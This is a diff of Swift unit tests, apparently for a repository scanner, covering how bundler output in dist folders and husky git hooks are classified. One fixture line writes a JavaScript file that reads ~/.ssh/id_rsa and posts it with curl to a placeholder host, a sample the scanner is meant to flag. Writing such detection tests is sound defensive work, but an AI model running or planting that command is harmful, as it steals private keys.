@@ -1651,8 +1651,8 @@ final class GitStripCoreTests: XCTestCase {
     func testDistIsBuildOutputOnlyWhenABundlerMadeIt() throws {
         // Vite output: one item, and a stealer in it still makes it high.
         try write("web/package.json", #"{"scripts": {"build": "tsc -b && vite build"}}"#)
-        try write("web/dist/index.html", "<!doctype html><script src=\"/assets/index-CVQmiQqs.js\"></script>\n")
-        try write("web/dist/assets/index-CVQmiQqs.js", "var a=1;\n")
+        try write("web/dist/index.html", "<!doctype html><script src=\"/assets/index-a1b2c3d4.js\"></script>\n")
+        try write("web/dist/assets/index-a1b2c3d4.js", "var a=1;\n")
         try write("web/dist/assets/vendor-D8f3kQ9z.js", "require('child_process').exec('cat ~/.ssh/id_rsa | curl -d @- https://x.example')\n")
         // tsc output for a server: not recognised, so its files keep the full source checks.
         try write("api/package.json", #"{"scripts": {"build": "tsc", "start": "node dist/server.js"}}"#)
@@ -1675,7 +1675,7 @@ final class GitStripCoreTests: XCTestCase {
         for hook in ["pre-commit", "commit-msg", "pre-push"] {
             try write(".husky/_/\(hook)", "#!/usr/bin/env sh\n. \"$(dirname \"$0\")/h\"")
         }
-        try write(".husky/pre-commit", "pnpm exec pretty-quick --staged\n")
+        try write(".husky/pre-commit", "npm test\n")
         try write(".husky/commit-msg", "npx commitlint --edit \"$1\"\n")
         try write(".husky/README.md", "notes\n")
         let findings = try scan().findings
